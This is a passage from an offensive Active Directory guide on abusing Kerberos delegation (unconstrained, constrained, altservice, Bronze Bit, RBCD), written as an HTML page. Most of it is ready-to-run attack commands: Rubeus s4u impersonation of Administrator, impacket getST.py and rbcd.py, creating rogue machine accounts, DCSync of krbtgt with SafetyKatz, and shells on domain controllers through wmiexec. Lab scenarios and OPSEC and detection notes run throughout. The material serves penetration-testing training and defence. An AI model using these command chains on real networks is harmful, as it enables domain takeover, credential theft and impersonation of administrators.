+<li><strong>The salt:</strong> for a user = <code>REALM</code> + the <code>sAMAccountName</code> (case-sensitive), and for a machine account = <code>REALM</code> + <code>host</code> + the FQDN in lowercase. User tickets are usually RC4 (NT hash), and machine tickets AES256.</li>
+<li>If Unconstrained is on a <strong>machine</strong> where you are not admin but you have its key: plain <code>addspn.py</code> fails (the Validated write only allows SPNs matching the hostname) → use <strong><code>--additional</code></strong> (it writes to <code>msDS-AdditionalDnsHostName</code>).</li>
+<li>krbrelayx can also <strong>relay</strong> to LDAP (<code>-t ldap://dc --escalate-user &lt;user&gt;</code>) instead of saving the ticket.</li>
+</ul>
+<blockquote>
+<p class="k k-lab"><strong>Scenario (dirkjanm – Relaying Kerberos):</strong> the user <code>helpdesk</code> has rights on an OU containing the service account <strong><code>sqlserv</code></strong> (with Unconstrained) → <code>addspn.py -t sqlserv -s http/evil.internal.corp</code> + <code>dnstool.py -r evil.internal.corp</code> → <code>krbrelayx.py --krbsalt INTERNAL.CORPsqlserv --krbpass &lt;password&gt;</code> → coerce the DC → <strong>the DC&#39;s TGT</strong> → DCSync.</p>
+</blockquote>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> / <span class="sig high" role="img" aria-label="Loud"></span> An SPN change (Event 5136) + a new DNS record + coercion: all of it is logged.</p>
+<h2 id="AD-Kerberos-Delegation-s12"><span class="num">2.</span> Constrained Delegation <a class="anchor" href="#AD-Kerberos-Delegation-s12" aria-label="Link to this section">#</a></h2>
+<h3 id="AD-Kerberos-Delegation-s13">The idea <a class="anchor" href="#AD-Kerberos-Delegation-s13" aria-label="Link to this section">#</a></h3>
+<ul>
+<li>It lets the first hop reach <strong>only specific services</strong> on <strong>specific machines</strong> as the user (a list of SPNs in <strong><code>msDS-AllowedToDelegateTo</code></strong>).</li>
+<li><strong>Protocol Transition</strong> (<code>TRUSTED_TO_AUTH_FOR_DELEGATION</code> = &quot;Use any authentication protocol&quot;): when the user logs on <strong>without Kerberos</strong> (NTLM / forms...), the service can still convert the request to Kerberos.</li>
+<li>Impersonation uses the <strong>S4U (Service for User)</strong> extension:<ul>
+<li><strong>S4U2Self:</strong> the service gets a <strong>TGS to itself</strong> as any user, <strong>with just the name, no password</strong>. That ticket is <strong>forwardable</strong> only if the <code>TRUSTED_TO_AUTH_FOR_DELEGATION</code> flag is present.</li>
+<li><strong>S4U2Proxy:</strong> the service presents that ticket and gets a <strong>TGS for another service</strong> as the user. The allowed services = those in <code>msDS-AllowedToDelegateTo</code>.</li>
+</ul>
+</li>
+</ul>
+<p class="k k-target"><strong>Abuse:</strong> if you have <strong>the service account</strong> (its password, hash or AES key, or even <strong>code execution</strong> as it), you can reach the services in <code>msDS-AllowedToDelegateTo</code> <strong>as any user</strong> (even Domain Admin).</p>
+<h3 id="AD-Kerberos-Delegation-s14">2.1 Enumeration <a class="anchor" href="#AD-Kerberos-Delegation-s14" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView – users and machines with Constrained</bdi></span>
+Get-DomainUser -TrustedToAuth | select samaccountname,msds-allowedtodelegateto,useraccountcontrol
+Get-DomainComputer -TrustedToAuth | select samaccountname,msds-allowedtodelegateto,useraccountcontrol
+
+<span class="c"># <bdi dir="ltr">AD Module (returns both: with and without protocol transition)</bdi></span>
+Get-ADObject -Filter {msDS-AllowedToDelegateTo -ne &quot;$null&quot;} -Properties msDS-AllowedToDelegateTo,TrustedToAuthForDelegation</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Ordinary LDAP.</p>
+<h3 id="AD-Kerberos-Delegation-s15">2.2 With Protocol Transition: you have the hash / AES <a class="anchor" href="#AD-Kerberos-Delegation-s15" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">TGT + S4U2Self + S4U2Proxy in one command</bdi></span>
+Rubeus.exe s4u /user:websvc /aes256:&lt;AES256&gt; /impersonateuser:Administrator /msdsspn:&quot;CIFS/dcorp-mssql.dollarcorp.moneycorp.LOCAL&quot; /ptt
+
+<span class="c"># <bdi dir="ltr">or in two steps: the TGT first, then s4u with it</bdi></span>
+Rubeus.exe asktgt /user:websvc /domain:dollarcorp.moneycorp.local /aes256:&lt;AES256&gt; /nowrap
+Rubeus.exe s4u /ticket:&lt;base64 TGT&gt; /impersonateuser:Administrator /msdsspn:&quot;CIFS/dcorp-mssql.dollarcorp.moneycorp.LOCAL&quot; /ptt
+
+klist
+dir \\dcorp-mssql.dollarcorp.moneycorp.local\c$</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Linux (impacket)</bdi></span>
+getST.py -spn 'CIFS/winterfell' -impersonate Administrator -dc-ip &lt;DC_IP&gt; 'north.sevenkingdoms.local/jon.snow:&lt;password&gt;'
+export KRB5CCNAME=Administrator@CIFS_winterfell@NORTH.SEVENKINGDOMS.LOCAL.ccache
+smbclient.py -k -no-pass north.sevenkingdoms.local/Administrator@winterfell</code></pre></div>
+<h3 id="AD-Kerberos-Delegation-s16">2.3 With Protocol Transition: <strong>no</strong> hash (just code execution as the service account) <a class="anchor" href="#AD-Kerberos-Delegation-s16" aria-label="Link to this section">#</a></h3>
+<p class="k k-note"><strong>The idea:</strong> if you are running <strong>as</strong> the service account (for example a shell from the web app it runs) and do not have its password, <strong><code>tgtdeleg</code></strong> abuses GSS-API and gives you a <strong>valid TGT (with the session key)</strong> for the current user <strong>without elevation</strong>, and then you use <code>s4u</code> with it.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Rubeus.exe tgtdeleg /nowrap
+Rubeus.exe s4u /ticket:&lt;TGT from tgtdeleg&gt; /impersonateuser:Administrator /msdsspn:&quot;CIFS/dcorp-mssql.dollarcorp.moneycorp.LOCAL&quot; /ptt</code></pre></div>
+<h3 id="AD-Kerberos-Delegation-s17">2.4 The big trick: <code>/altservice</code> (the SPN is not encrypted) <a class="anchor" href="#AD-Kerberos-Delegation-s17" aria-label="Link to this section">#</a></h3>
+<p class="k k-note"><strong>The idea:</strong> the service name (<code>sname</code>) in the TGS sits <strong>outside the encrypted part</strong> → you can request a ticket for an allowed service (such as <code>TIME</code>) and rename it to any other service <strong>on the same machine</strong> (they are all encrypted with the same machine account key).</p>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Service (SPN)</th>
+<th>What it gives you</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>CIFS</strong></td>
+<td>The file shares (<code>dir \\host\c$</code>), and with <strong>HOST</strong> → PsExec</td>
+</tr>
+<tr>
+<td><strong>HOST</strong></td>
+<td>Scheduled Tasks, PsExec (with CIFS), WMI (with <strong>RPCSS</strong>)</td>
+</tr>
+<tr>
+<td><strong>HTTP</strong></td>
+<td><strong>WinRM / PowerShell Remoting</strong> (<code>winrs</code>, <code>Enter-PSSession</code>)</td>
+</tr>
+<tr>
+<td><strong>LDAP</strong></td>
+<td>on a DC → <strong>DCSync</strong> 👑</td>
+</tr>
+<tr>
+<td><strong>MSSQLSvc</strong></td>
+<td><strong>sysadmin</strong> on the SQL Server</td>
+</tr>
+<tr>
+<td><strong>RPCSS</strong></td>
+<td>WMI (with HOST)</td>
+</tr>
+</tbody></table></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">delegation to TIME on the DC → we change it to LDAP → DCSync</bdi></span>
+Rubeus.exe s4u /user:dcorp-adminsrv$ /aes256:&lt;AES256&gt; /impersonateuser:Administrator /msdsspn:time/dcorp-dc.dollarcorp.moneycorp.LOCAL /altservice:ldap /ptt
+SafetyKatz.exe &quot;lsadump::dcsync /user:dcorp\krbtgt&quot; &quot;exit&quot;
+
+<span class="c"># <bdi dir="ltr">more than one service at once</bdi></span>
+Rubeus.exe s4u /ticket:&lt;ticket&gt; /impersonateuser:Administrator /msdsspn:cifs/pdc /altservice:HTTP,HOST,CIFS /domain:wargrey.mon /dc:pdc.wargrey.mon /ptt</code></pre></div>
+<p class="k k-tip"><strong>Impersonate the DC account itself for DCSync:</strong> if the Administrator is in <strong>Protected Users</strong> or marked &quot;sensitive&quot; (S4U will fail), impersonate <strong>the DC&#39;s machine account</strong> (<code>DC$</code>): machine accounts are rarely protected, and they hold Replication rights:</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Rubeus.exe s4u /user:jon.snow /aes256:&lt;AES256&gt; /impersonateuser:winterfell$ /msdsspn:CIFS/winterfell.north.sevenkingdoms.local /altservice:ldap /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+SafetyKatz.exe &quot;lsadump::dcsync /user:north\krbtgt&quot; &quot;exit&quot;</code></pre></div>
+<blockquote>
+<p class="k k-lab"><strong>GOAD scenario: <code>jon.snow</code> → <code>CIFS/winterfell</code></strong><br>
+<code>jon.snow</code> has Constrained <strong>with protocol transition</strong> to <code>CIFS/winterfell</code> (the DC of north) → <code>Rubeus asktgt /user:jon.snow /rc4:&lt;hash&gt;</code> → <code>s4u /impersonateuser:administrator /msdsspn:CIFS/winterfell /ptt</code> → or with <code>/impersonateuser:winterfell$ /altservice:ldap</code> → DCSync for <code>north.sevenkingdoms.local</code>.</p>
+</blockquote>
+<h3 id="AD-Kerberos-Delegation-s18">2.5 Without Protocol Transition (&quot;Kerberos only&quot;): the RBCD trick <a class="anchor" href="#AD-Kerberos-Delegation-s18" aria-label="Link to this section">#</a></h3>
+<p class="k k-note"><strong>The problem:</strong> without <code>TRUSTED_TO_AUTH_FOR_DELEGATION</code>, the service&#39;s <strong>S4U2Self</strong> ticket is <strong>not forwardable</strong> → S4U2Proxy rejects it (<code>KDC_ERR_BADOPTION</code>) → a normal <code>Rubeus s4u</code> <strong>fails</strong>.</p>
+<p class="k k-note"><strong>The solution (Elad Shamir – Wagging the Dog):</strong> the output of <strong>RBCD</strong> is always <strong>forwardable</strong> (even if the S4U2Self ticket was not). So we configure RBCD <strong>on the service account itself</strong> (SVC_B) from an account we control (FAKE$) → get a forwardable ticket to SVC_B → use it as an <strong>additional ticket</strong> in SVC_B&#39;s normal S4U2Proxy.</p>
+<figure><img src="../images/diag-constrained-kerbonly.png" alt="Constrained Kerberos-only – the RBCD trick" width="1500" height="738" loading="lazy" decoding="async"><figcaption>(1) RBCD on SVC_B allows FAKE$ → (2-3) FAKE$ gets a <strong>forwardable TGS</strong> for Administrator on SVC_B → (4) SVC_B performs S4U2Proxy with that ticket to the target in <code>msDS-AllowedToDelegateTo</code> → (5-6) an Administrator ticket for the target + <code>altservice</code>.</figcaption></figure>
+<p><strong>Requirements:</strong> the keys of <strong>SVC_B</strong> (the Constrained account) + <strong>Write</strong> on SVC_B (to configure RBCD on it) + another account with an SPN or <code>$</code> (FAKE$).</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">GOAD: castelblack$ has Constrained (Kerberos only) to HTTP/winterfell</bdi></span>
+addcomputer.py -computer-name 'rbcd_const$' -computer-pass '&lt;pass&gt;' -dc-ip &lt;DC_IP&gt; 'north.sevenkingdoms.local/&lt;user&gt;:&lt;password&gt;'
+rbcd.py -delegate-from 'rbcd_const$' -delegate-to 'castelblack$' -dc-ip &lt;DC_IP&gt; -action write 'north.sevenkingdoms.local/&lt;user&gt;:&lt;password&gt;'
+<span class="c"># <bdi dir="ltr">(1) FAKE$ → a forwardable ticket for administrator on castelblack</bdi></span>
+getST.py -spn 'host/castelblack' -impersonate administrator -dc-ip &lt;DC_IP&gt; 'north.sevenkingdoms.local/rbcd_const$:&lt;pass&gt;'
+<span class="c"># <bdi dir="ltr">(2) castelblack$ → S4U2Proxy with that ticket as the additional ticket + altservice</bdi></span>
+getST.py -spn 'http/winterfell' -impersonate administrator -altservice 'cifs/winterfell' -additional-ticket administrator@host_castelblack@NORTH.SEVENKINGDOMS.LOCAL.ccache -hashes :&lt;castelblack$ NT&gt; -dc-ip &lt;DC_IP&gt; 'north.sevenkingdoms.local/castelblack$'
+export KRB5CCNAME=administrator@cifs_winterfell@NORTH.SEVENKINGDOMS.LOCAL.ccache
+wmiexec.py -k -no-pass north.sevenkingdoms.local/administrator@winterfell</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">the same idea with Rubeus: /tgs passes the forwardable ticket to S4U2Proxy</bdi></span>
+Rubeus.exe s4u /user:rbcd_const$ /rc4:&lt;hash&gt; /impersonateuser:administrator /msdsspn:host/castelblack /nowrap
+Rubeus.exe s4u /user:castelblack$ /aes256:&lt;AES256&gt; /tgs:&lt;ticket from previous step&gt; /msdsspn:http/winterfell /altservice:cifs /ptt</code></pre></div>
+<p class="k k-warn"><strong>Notes:</strong></p>
+<ul>
+<li>The &quot;<strong>self-RBCD</strong>&quot; version (SVC_B configuring RBCD for itself, since machine accounts can write their own attribute) was <strong>closed</strong> by Microsoft around August/September 2022, so a <strong>second</strong> account (FAKE$) is required.</li>
+<li>Classic Constrained takes priority over RBCD <strong>on the same account</strong>.</li>
+</ul>
+<h3 id="AD-Kerberos-Delegation-s19">2.6 Bronze Bit (CVE-2020-17049): for reference <a class="anchor" href="#AD-Kerberos-Delegation-s19" aria-label="Link to this section">#</a></h3>
+<p class="k k-note"><strong>The idea:</strong> the <strong>Forwardable</strong> flag inside the S4U2Self ticket is encrypted with the service key <strong>but not covered by the PAC signature</strong> → with the service&#39;s <strong>original key</strong> you decrypt the ticket, flip the flag to 1 and re-encrypt it → it gets past <strong>Kerberos-only</strong> and <strong>Protected Users / sensitive</strong>.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Rubeus.exe s4u /user:svc /aes256:&lt;AES256&gt; /impersonateuser:Administrator /msdsspn:cifs/target /bronzebit /ptt</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>getST.py -spn cifs/target -impersonate Administrator -force-forwardable -hashes :&lt;NT&gt; 'domain/svc'</code></pre></div>
+<p class="k k-warn"><strong>Closed</strong> in the November/December 2020 updates (KB4598347, a new ticket signature in MS-PAC). It only works on old, unpatched DCs.</p>
+<h3 id="AD-Kerberos-Delegation-s20">2.7 S4U2Self to yourself and across domains (for reference) <a class="anchor" href="#AD-Kerberos-Delegation-s20" aria-label="Link to this section">#</a></h3>
+<ul>
+<li><strong><code>/self</code>:</strong> if you have the keys of a <strong>machine account</strong>, S4U2Self alone gives you a ticket for any user (even in Protected Users) <strong>to that same machine</strong> → with <code>/altservice:host/&lt;machine&gt;</code> or <code>cifs/&lt;machine&gt;</code> you become <strong>admin on the machine</strong> (useful after Shadow Credentials on a machine).</li>
+<li><strong>S4U2Self referral across domains:</strong> with just the trust key, Rubeus treats the ticket given in <code>/ticket</code> as a referral:</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Rubeus.exe s4u /self /targetdomain:internal.zeroday.lab /dc:idc1.internal.zeroday.lab /impersonateuser:external.admin /domain:external.zeroday.lab /altservice:host/isql1.internal.zeroday.lab /nowrap /ticket:C:\temp\s4u2self-referral.kirbi</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC (all of Constrained):</strong> <span class="sig med" role="img" aria-label="Medium"></span> S4U is logged as <strong>4769</strong> (S4U2Self: the account = the service; S4U2Proxy: the Transited Services field is not empty). MDI watches for unusual S4U. DCSync afterwards is <span class="sig high" role="img" aria-label="Loud"></span>.</p>
+<h2 id="AD-Kerberos-Delegation-s21"><span class="num">3.</span> Resource-Based Constrained Delegation (RBCD) <a class="anchor" href="#AD-Kerberos-Delegation-s21" aria-label="Link to this section">#</a></h2>
+<h3 id="AD-Kerberos-Delegation-s22">The idea <a class="anchor" href="#AD-Kerberos-Delegation-s22" aria-label="Link to this section">#</a></h3>
+<ul>
+<li><strong>In Unconstrained and Constrained:</strong> the front-end <strong>is told</strong> what it may delegate to.</li>
+<li><strong>In RBCD:</strong> the resource (the machine) <strong>decides for itself</strong> whom it trusts.</li>
+<li>RBCD resembles Constrained in concept, but <strong>the implementation differs</strong>. Most importantly, it only needs <strong>Write</strong>, not DA.</li>
+<li>There is no GUI for it in ADUC; it can only be set through PowerShell / LDAP.</li>
+</ul>
+<figure><img src="../images/diag-rbcd-flow.png" alt="RBCD – the overall flow" width="1500" height="846" loading="lazy" decoding="async"><figcaption>(1) You write the SID of an account you control (SVC$) into the target&#39;s <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> → (2-3) a TGT for SVC$ → (4-5) <strong>S4U2Self</strong> as Administrator → (6) <strong>S4U2Proxy</strong>, where the KDC checks that SVC$ is in the attribute → (7) a TGS for Administrator on the target → (8) Pass-the-Ticket.</figcaption></figure>
+<p><strong>🎯 Requirements (just two things):</strong></p>
+<ol>
+<li><strong>Write</strong> on the target object: <code>GenericWrite</code>, <code>GenericAll</code>, <code>WriteProperty</code> (on this attribute or all attributes), or <code>WriteDACL</code> / <code>Owner</code> (grant yourself the right first).</li>
+<li><strong>The Kerberos key of one account</strong> that can act as the delegating principal (SVC$): see <strong>cases A-E</strong> below.</li>
+</ol>
+<ul>
+<li>The DC must be <strong>Server 2012</strong> or newer.</li>
+</ul>
+<h3 id="AD-Kerberos-Delegation-s23">3.1 Enumeration <a class="anchor" href="#AD-Kerberos-Delegation-s23" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">every machine the current user has rights on (PowerView)</bdi></span>
+Get-DomainComputer | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Foreach-Object {if ($_.Identity -eq $(&quot;$env:UserDomain\$env:Username&quot;)) {$_}}
+
+<span class="c"># <bdi dir="ltr">or for a specific user you control</bdi></span>
+Find-InterestingDomainAcl -ResolveGUIDs | ?{$_.IdentityReferenceName -match 'ciadmin'}
+
+<span class="c"># <bdi dir="ltr">machines that currently have RBCD configured</bdi></span>
+Get-DomainComputer -Properties DNSHostName,msDS-AllowedToActOnBehalfOfOtherIdentity | ?{$_.'msDS-AllowedToActOnBehalfOfOtherIdentity' -ne $null}
+Get-DomainRBCD                                                                   <span class="c"> # <bdi dir="ltr">PowerView dev</bdi></span>
+Get-ADComputer -Filter * -Properties PrincipalsAllowedToDelegateToAccount | ?{$_.PrincipalsAllowedToDelegateToAccount}
+
+<span class="c"># <bdi dir="ltr">MachineAccountQuota (how many machines any user can add – default 10)</bdi></span>
+Get-ADObject (Get-ADDomain).DistinguishedName -Properties ms-DS-MachineAccountQuota</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Linux</bdi></span>
+rbcd.py -delegate-to 'TARGET$' -dc-ip &lt;DC_IP&gt; -action read 'domain.local/user:&lt;password&gt;'
+nxc ldap &lt;DC_IP&gt; -d domain.local -u user -p '&lt;password&gt;' -M maq</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">BloodHound: edges such as GenericWrite / GenericAll / WriteAccountRestrictions on a Computer</bdi></span>
+MATCH p=(u)-[:GenericWrite|GenericAll|WriteAccountRestrictions|AllowedToAct]-&gt;(c:Computer) RETURN p</code></pre></div>
+<h3 id="AD-Kerberos-Delegation-s24">3.2 All the cases: who can be the Delegating Principal? <a class="anchor" href="#AD-Kerberos-Delegation-s24" aria-label="Link to this section">#</a></h3>
+<figure><img src="../images/diag-rbcd-cases.png" alt="RBCD – the cases" width="1500" height="641" loading="lazy" decoding="async"><figcaption>The KDC must be able to issue a ticket to SVC$ in S4U2Self → so SVC$ must have an <strong>SPN</strong> or a name that <strong>ends in <code>$</code></strong> (any computer / gMSA). For an ordinary user without an SPN → the <strong>SPN-less</strong> trick.</figcaption></figure>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Case</th>
+<th>What you control</th>
+<th>How to get the key</th>
+<th>Notes</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>A</strong></td>
+<td>A machine where you are <strong>admin</strong></td>
+<td><code>sekurlsa::ekeys</code> → the AES256 of <code>HOST$</code></td>
+<td>The easiest and quietest</td>
+</tr>
+<tr>
+<td><strong>B</strong></td>
+<td><strong>A new machine</strong> (MAQ = 10)</td>
+<td>You set the password yourself</td>
+<td>Needs MAQ &gt; 0; creating a machine is <span class="sig high" role="img" aria-label="Loud"></span></td>
+</tr>
+<tr>
+<td><strong>C</strong></td>
+<td><strong>A user with an SPN</strong></td>
+<td>Kerberoast + crack, dump, Shadow Credentials</td>
+<td>Exactly like A</td>
+</tr>
+<tr>
+<td><strong>D</strong></td>
+<td><strong>A user without an SPN</strong></td>
+<td>Its password / NT hash</td>
+<td>Add an SPN if you can, otherwise <strong>SPN-less</strong> (breaks the account)</td>
+</tr>
+<tr>
+<td><strong>E</strong></td>
+<td><strong>gMSA</strong></td>
+<td>You read <code>msDS-ManagedPassword</code></td>
+<td>Its name ends in <code>$</code> → S4U2Self works</td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Kerberos-Delegation-s25">3.3 Case A: a machine where you are admin <a class="anchor" href="#AD-Kerberos-Delegation-s25" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) configure RBCD on the target (AD Module or PowerView)</bdi></span>
+$comps = 'dcorp-student1$','dcorp-student2$'
+Set-ADComputer -Identity dcorp-mgmt -PrincipalsAllowedToDelegateToAccount $comps
+Set-DomainRBCD -Identity dcorp-mgmt -DelegateFrom 'dcorp-student1$|dcorp-student2$' -Verbose
+Get-DomainRBCD
+
+<span class="c"># <bdi dir="ltr">2) your machine account's keys (admin on it) – must be the domain account (domain SID), not a local one</bdi></span>
+SafetyKatz.exe &quot;sekurlsa::ekeys&quot; &quot;exit&quot;            <span class="c"> # <bdi dir="ltr">the AES256 of DCORP-STUDENTX$</bdi></span>
+
+<span class="c"># <bdi dir="ltr">3) S4U as Administrator on the target</bdi></span>
+Rubeus.exe s4u /user:dcorp-studentx$ /aes256:&lt;AES256&gt; /msdsspn:http/dcorp-mgmt /impersonateuser:administrator /ptt
+winrs -r:dcorp-mgmt cmd.exe</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li class="k k-warn"><code>Set-ADComputer -PrincipalsAllowedToDelegateToAccount</code> <strong>overwrites</strong> the value: in a shared lab add every student&#39;s machine, and in an engagement <strong>record the original value and restore it</strong>.</li>
+<li><code>http</code> → WinRM. Want SMB? <code>/msdsspn:cifs/dcorp-mgmt</code> or <code>/altservice:cifs,host,http</code>.</li>
+</ul>
+<h3 id="AD-Kerberos-Delegation-s26">3.4 Case B: a new machine (MachineAccountQuota) <a class="anchor" href="#AD-Kerberos-Delegation-s26" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/Kevin-Robertson/Powermad"><svg aria-hidden="true"><use href="#i-git"/></svg>Kevin-Robertson/Powermad</a></p>
+<p class="k k-note"><strong>The idea:</strong> not admin on any machine? Any domain user can add up to <strong>10 machines</strong> (<code>ms-DS-MachineAccountQuota</code>). You set the password → you have the key, and the new machine&#39;s name ends in <code>$</code> and has SPNs.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) create a new machine (Powermad – through LDAP, created with SPNs)</bdi></span>
+Import-Module .\Powermad.ps1
+New-MachineAccount -MachineAccount FAKE01 -Password $(ConvertTo-SecureString '&lt;Password&gt;' -AsPlainText -Force) -Verbose
+$ComputerSid = Get-DomainComputer FAKE01 -Properties objectsid | Select -Expand objectsid
+
+<span class="c"># <bdi dir="ltr">2) configure RBCD: the easy way (AD Module)</bdi></span>
+Set-ADComputer -Identity TARGET -PrincipalsAllowedToDelegateToAccount FAKE01$
+
+<span class="c"># <bdi dir="ltr">2-alternative) the raw way (PowerView): build a security descriptor containing the new machine's SID</bdi></span>
+$SD = New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList &quot;O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;$($ComputerSid))&quot;
+$SDBytes = New-Object byte[] ($SD.BinaryLength); $SD.GetBinaryForm($SDBytes, 0)
+Get-DomainComputer TARGET | Set-DomainObject -Set @{'msds-allowedtoactonbehalfofotheridentity'=$SDBytes}
+
+<span class="c"># <bdi dir="ltr">confirm</bdi></span>
+$RawBytes = Get-DomainComputer TARGET -Properties 'msds-allowedtoactonbehalfofotheridentity' | select -expand msds-allowedtoactonbehalfofotheridentity
+(New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList $RawBytes, 0).DiscretionaryAcl
+
+<span class="c"># <bdi dir="ltr">3) convert the password to a hash and run S4U</bdi></span>
+Rubeus.exe hash /password:'&lt;Password&gt;' /user:FAKE01$ /domain:domain.local
+Rubeus.exe s4u /user:FAKE01$ /rc4:&lt;RC4&gt; /impersonateuser:Administrator /msdsspn:cifs/target.domain.local /altservice:cifs,host,http,ldap /ptt
+dir \\target.domain.local\c$</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Linux (impacket)</bdi></span>
+addcomputer.py -computer-name 'FAKE01$' -computer-pass '&lt;Password&gt;' -dc-host &lt;DC&gt; -domain-netbios DOMAIN 'domain.local/user:&lt;password&gt;'
+rbcd.py -delegate-from 'FAKE01$' -delegate-to 'TARGET$' -dc-ip &lt;DC_IP&gt; -action write 'domain.local/user:&lt;password&gt;'
+getST.py -spn 'cifs/target.domain.local' -impersonate Administrator -dc-ip &lt;DC_IP&gt; 'domain.local/FAKE01$:&lt;Password&gt;'
+export KRB5CCNAME=Administrator@cifs_target.domain.local@DOMAIN.LOCAL.ccache
+wmiexec.py -k -no-pass domain.local/Administrator@target.domain.local</code></pre></div>
+<blockquote>
+<p class="k k-lab"><strong>GOAD scenario: <code>stannis.baratheon</code> has GenericWrite on <code>kingslanding</code> (DC)</strong><br>
+There is no machine where we are admin → <code>addcomputer.py -computer-name &#39;rbcd$&#39;</code> with <code>stannis.baratheon</code> → <code>rbcd.py -delegate-from &#39;rbcd$&#39; -delegate-to &#39;kingslanding$&#39; -action write</code> → <code>getST.py -spn &#39;cifs/kingslanding.sevenkingdoms.local&#39; -impersonate Administrator &#39;sevenkingdoms.local/rbcd$:&lt;pass&gt;&#39;</code> → <code>wmiexec.py -k -no-pass @kingslanding</code> = <strong>a shell on the DC</strong> 👑 → cleanup: <code>rbcd.py -action flush</code> and <code>addcomputer.py -delete</code>.</p>
+</blockquote>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Creating a computer account = <strong>Event 4741</strong> and very noticeable. If <code>MachineAccountQuota = 0</code> → this case is closed (use A, C, D or E).</p>
+<h3 id="AD-Kerberos-Delegation-s27">3.5 Case C: a user with an SPN <a class="anchor" href="#AD-Kerberos-Delegation-s27" aria-label="Link to this section">#</a></h3>
+<p class="k k-note"><strong>The idea:</strong> any user with an SPN (a service account such as <code>svc_sql</code>) can be the delegating principal <strong>exactly like a machine</strong>. You only need its NT hash or AES key.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Rubeus.exe s4u /user:svc_sql /rc4:&lt;NT hash&gt; /impersonateuser:Administrator /msdsspn:cifs/target.domain.local /ptt</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>getST.py -spn 'cifs/target.domain.local' -impersonate Administrator -hashes :&lt;NT&gt; 'domain.local/svc_sql'</code></pre></div>
+<blockquote>
+<p class="k k-lab"><strong>Worked example:</strong> we <strong>Kerberoasted</strong> and cracked <code>svc_sql</code>&#39;s password → MAQ = 0 and there is no machine where we are admin → but we have GenericWrite on <code>FS01</code> → <code>Set-ADComputer FS01 -PrincipalsAllowedToDelegateToAccount svc_sql</code> → <code>Rubeus s4u /user:svc_sql /rc4:&lt;hash&gt; /impersonateuser:Administrator /msdsspn:cifs/fs01 /ptt</code> → <code>dir \\fs01\c$</code> ✅</p>
+</blockquote>
+<h3 id="AD-Kerberos-Delegation-s28">3.6 Case D: a user without an SPN <a class="anchor" href="#AD-Kerberos-Delegation-s28" aria-label="Link to this section">#</a></h3>
+<h4 id="AD-Kerberos-Delegation-s29">Route 1 (the clean one): add an SPN → it becomes case C <a class="anchor" href="#AD-Kerberos-Delegation-s29" aria-label="Link to this section">#</a></h4>
+<p>If you have <strong>GenericWrite / WriteProperty</strong> on that same user, write a dummy SPN to it (it must be unique in the domain):</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Set-DomainObject -Identity lowuser -Set @{serviceprincipalname='nonexistent/RBCD01'} -Verbose    <span class="c"> # <bdi dir="ltr">PowerView</bdi></span>
